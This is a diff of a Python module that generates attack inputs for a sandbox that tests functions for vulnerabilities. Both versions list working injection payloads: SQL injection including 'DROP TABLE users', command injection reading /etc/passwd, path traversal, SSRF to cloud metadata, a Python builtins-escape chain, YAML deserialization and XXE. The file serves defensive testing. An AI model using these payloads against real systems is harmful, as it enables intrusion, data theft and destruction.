@@ -1,107 +1,97 @@
-"""
-3-stage adversarial test case generator.
-Stages 1+2: FREE, no LLM, deterministic.
-Stage 3: gemini-2.0-flash — semantic inputs specific to this function.
+"""Attack inputs for the sandbox.
+
+Stage 1: a fixed list per vulnerability class. No model is needed.
+Stage 2: a model writes inputs for one particular function, for example to get past its filter.
+
+The inputs contain places that the sandbox fills in, so that it can see whether they worked:
+    {canary}   path of a file that does not exist. Only an executed payload can create it.
+    {secret}   path of a file outside of the folder that the function should use
+    {one}      1 or 2: `1={one}` is true or false, only a database can tell the difference
+    {port}     port of a small web server on 127.0.0.1 inside the sandbox
+    {evil}     host name that a redirect must not lead to
+    {word}     a text constant of the reviewed code; {name} is its last path component
+Nobody has to believe a model here: a payload counts only if its effect was seen.
 """
 from __future__ import annotations
-import ast, os, json
-from dotenv import load_dotenv
-from google import genai
-from google.genai import types
-from src.models import TestCase
-from src.prompts import ADVERSARIAL_STAGE3_SYSTEM, ADVERSARIAL_STAGE3_USER
 
-load_dotenv()
-_client = OpenAI(api_key=os.environ["OPENAI_API_KEY"])  # no base_url — defaults to OpenAI
-MODEL = "gpt-5.4-mini"
+from src import llm
+from src.detector.patterns import masked
+from src.models import VulnerabilityType as V
+from src.prompts import ADVERSARIAL_SYSTEM, ADVERSARIAL_USER, wrap_untrusted
+from src.source import FunctionUnit
 
-# Stage 1: Boundary Values (FREE)
-BOUNDARY: list[TestCase] = [
-    TestCase(input_value="",           attack_type="BOUNDARY", description="empty string"),
-    TestCase(input_value="A" * 10_000, attack_type="BOUNDARY", description="10k chars"),
-    TestCwase(input_value="\x00",       attack_type="BOUNDARY", description="null byte"),
-    TestCase(input_value="0",          attack_type="BOUNDARY", description="zero"),
-    TestCase(input_value="-1",         attack_type="BOUNDARY", description="negative"),
-    TestCase(input_value="2147483648", attack_type="BOUNDARY", description="INT32_MAX+1"),
-]
+_UP = "../" * 10
 
-# Stage 2: Injection Payloads (FREE)
-SQL_PL: list[TestCase] = [
-    TestCase(input_value="' OR '1'='1",                                attack_type="SQL_INJECTION", description="auth bypass"),
-    TestCase(input_value="'; DROP TABLE users; --",                     attack_type="SQL_INJECTION", description="destructive"),
-    TestCase(input_value="' UNION SELECT username,password FROM users --", attack_type="SQL_INJECTION", description="data extraction"),
-    TestCase(input_value="1' AND SLEEP(5)--",                           attack_type="SQL_INJECTION", description="time-based blind"),
-]
-PATH_PL: list[TestCase] = [
-    TestCase(input_value="../../../etc/passwd",    attack_type="PATH_TRAVERSAL", description="Unix passwd"),
-    TestCase(input_value="%2e%2e%2fetc%2fpasswd", attack_type="PATH_TRAVERSAL", description="URL-encoded"),
-    TestCase(input_value="....//....//etc/passwd", attack_type="PATH_TRAVERSAL", description="double-dot bypass"),
-    TestCase(input_value="/etc/passwd",            attack_type="PATH_TRAVERSAL", description="absolute path"),
-]
-CMD_PL: list[TestCase] = [
-    TestCase(input_value="127.0.0.1; cat /etc/passwd", attack_type="COMMAND_INJECTION", description="semicolon chain"),
-    TestCase(input_value="127.0.0.1 | id",             attack_type="COMMAND_INJECTION", description="pipe to id"),
-    TestCase(input_value="$(whoami)",                   attack_type="COMMAND_INJECTION", description="command substitution"),
-    TestCase(input_value="`id`",                        attack_type="COMMAND_INJECTION", description="backtick"),
-]
-SSRF_PL: list[TestCase] = [
-    TestCase(input_value="http://169.254.169.254/latest/meta-data/", attack_type="SSRF", description="AWS metadata"),
-    TestCase(input_value="http://localhost:6379/",                    attack_type="SSRF", description="internal Redis"),
-    TestCase(input_value="file:///etc/passwd",                        attack_type="SSRF", description="file:// scheme"),
-]
+PAYLOADS: dict[V, list[str]] = {
+    V.SQL_INJECTION: [
+        "' OR 1={one} --",
+        "0 OR 1={one}",
+        "x' OR 1={one} --",                # passes a check of the first letters
+        '" OR 1={one} --',
+        "%' OR 1={one} --",
+        "') OR 1={one} --",
+        "0) OR 1={one} --",
+    ],
+    V.COMMAND_INJECTION: [
+        "; touch {canary} #",
+        "$(touch {canary})",               # also works between double quotes
+        "'; touch {canary} #",
+        '"; touch {canary} #',
+        "| touch {canary} #",
+        "\ntouch {canary} #",
+        "x;touch${IFS}{canary}",           # no space
+    ],
+    V.CODE_INJECTION: [
+        "open('{canary}', 'w')",
+        "0\nopen('{canary}', 'w')",
+        "__import__('os').system('touch {canary}')",
+        # Without builtins: from an empty tuple to a class whose module still has them
+        "[c for c in ().__class__.__base__.__subclasses__() if c.__name__ == 'catch_warnings'][0]"
+        "()._module.__builtins__['open']('{canary}', 'w')",
+    ],
+    V.INSECURE_DESERIALIZATION: [          # the sandbox adds pickled objects in several encodings
+        '!!python/object/apply:os.system ["touch {canary}"]',
+    ],
+    V.PATH_TRAVERSAL: [
+        _UP + "{secret}",
+        "{secret}",                        # os.path.join() drops the base folder
+        "../{name}_private/secret",        # "/srv/data_private" starts with "/srv/data"
+        "....//" * 10 + "{secret}",        # becomes "../" when "../" is removed once
+        "%2e%2e%2f" * 10 + "{secret}",     # becomes "../" when the check comes before unquote()
+        "%2f{secret}",
+    ],
+    V.SSRF: [
+        "http://127.0.0.1:{port}/",
+        "127.0.0.1:{port}",
+        "http://localhost:{port}/",
+        "http://127.1:{port}/",            # other ways to write 127.0.0.1
+        "http://2130706433:{port}/",
+        "https://127.1:{port}/",
+        "{word}@127.0.0.1:{port}/",        # https://trusted.example@127.0.0.1/
+        "http://127.0.0.1:{port}/?{word}",
+        "@127.0.0.1:{port}/",
+    ],
+    V.OPEN_REDIRECT: [
+        "https://{evil}/",
+        "//{evil}/",
+        "/\\{evil}/",
+        "/\t/{evil}/",
+        "https://{evil}/?{word}",
+        "{word}@{evil}/",
+        "https://{word}.{evil}/",
+    ],
+    V.XXE: [
+        '<!DOCTYPE r [<!ENTITY x SYSTEM "file://{secret}">]><r><a>&x;</a></r>',
+    ],
+}
 
 
-def _surfaces(code: str) -> list[str]:
-    """AST-based surface detection — deterministic, zero cost."""
-    srf: set[str] = set()
+def model_payloads(unit: FunctionUnit, vuln_type: V) -> list[str]:
+    """Asks a model for inputs that fit this function. An error only means: no further inputs."""
     try:
-        tree = ast.parse(code)
-    except SyntaxError:
-        return ["UNKNOWN"]
-    for n in ast.walk(tree):
-        if not isinstance(n, ast.Call):
-            continue
-        nm = (n.func.attr if isinstance(n.func, ast.Attribute)
-              else n.func.id if isinstance(n.func, ast.Name) else "")
-        if nm in ("execute", "executemany"):                     srf.add("SQL")
-        if nm in ("open", "read", "write", "listdir"):           srf.add("FILESYSTEM")
-        if nm in ("run", "call", "system", "popen", "Popen"):    srf.add("SHELL")
-        if nm in ("urlopen", "get", "post", "request", "fetch"): srf.add("NETWORK")
-        if nm in ("loads", "load") and "pickle" in code:        srf.add("SERIALIZATION")
-        if "xml" in code.lower() or "etree" in code.lower():    srf.add("XML")
-        if nm == "redirect":                                     srf.add("REDIRECT")
-    return list(srf)
-
-
-def _stage3(code: str, surfaces: list[str]) -> list[TestCase]:
-    """Gemini generates inputs that attack THIS function's specific logic."""
-    try:
-        response = _client.models.generate_content(
-            model=MODEL,
-            contents=ADVERSARIAL_STAGE3_USER.format(
-                code=code,
-                attack_surface=", ".join(surfaces) or "none"
-            ),
-            config=types.GenerateContentConfig(
-                system_instruction=ADVERSARIAL_STAGE3_SYSTEM,
-                response_mime_type="application/json",
-            ),
-        )
-        raw = response.text.strip()
-        if raw.startswith("```"):
-            raw = "\n".join(raw.split("\n")[1:-1])
-        return [TestCase(**i) for i in json.loads(raw) if isinstance(i, dict)]
-    except Exception:
-        return []  # Stage 3 failure is non-fatal — stages 1+2 still ran
-
-
-def generate_test_cases(code: str) -> list[TestCase]:
-    """Full 3-stage generation. Returns all test cases to run."""
-    srfs  = _surfaces(code)
-    cases = list(BOUNDARY)
-    if "SQL" in srfs:        cases.extend(SQL_PL)
-    if "FILESYSTEM" in srfs: cases.extend(PATH_PL)
-    if "SHELL" in srfs:      cases.extend(CMD_PL)
-    if "NETWORK" in srfs:    cases.extend(SSRF_PL)
-    cases.extend(_stage3(code, srfs))
-    return cases
+        answer = llm.ask_openai(ADVERSARIAL_SYSTEM, ADVERSARIAL_USER.format(
+            vuln_type=vuln_type.value, examples="\n".join(PAYLOADS[vuln_type]), code=wrap_untrusted(masked(unit.snippet, unit.source))))
+        payloads = answer["payloads"]
+        return [p for p in payloads if isinstance(p, str) and len(p) < 2000][:10]
+    except (llm.ModelError, KeyError, TypeError):
+        return []
